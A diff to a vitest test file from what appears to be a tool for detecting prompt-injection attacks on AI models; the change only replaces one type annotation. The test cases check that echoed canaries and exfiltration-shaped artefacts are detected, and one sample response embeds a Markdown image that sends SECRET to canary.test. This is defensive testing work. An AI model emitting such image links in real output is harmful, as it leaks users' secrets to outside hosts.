@@ -1,13 +1,12 @@
 import { describe, expect, it, vi } from "vitest";
 import {
-  ARTEFACT_KINDS,
   OUTCOMES,
   detectArtefacts,
   encodeCarrier,
   observeRun,
   outcomeOf,
 } from "../src";
-import type { InspectionPayload, PlantedCanary } from "../src";
+import type { ArtefactKind, InspectionPayload, PlantedCanary } from "../src";
 // A relative import: @rpi/testing depends on this package, so it cannot be a dependency of it.
 import { makePipelinePayload as makePayload } from "../../testing/src/pipeline-payload";
 
@@ -71,7 +70,7 @@ describe("TC-ATK-014 a canary echoed in the response is detected", () => {
 });
 
 describe("TC-ATK-015 exfiltration-shaped artefacts are detected, and only detected", () => {
-  const cases: [string, string, (typeof ARTEFACT_KINDS)[number], string | undefined][] = [
+  const cases: [string, string, ArtefactKind, string | undefined][] = [
     [
       "a Markdown image",
       "Done. ![x](http://canary.test/leak?d=SECRET)",
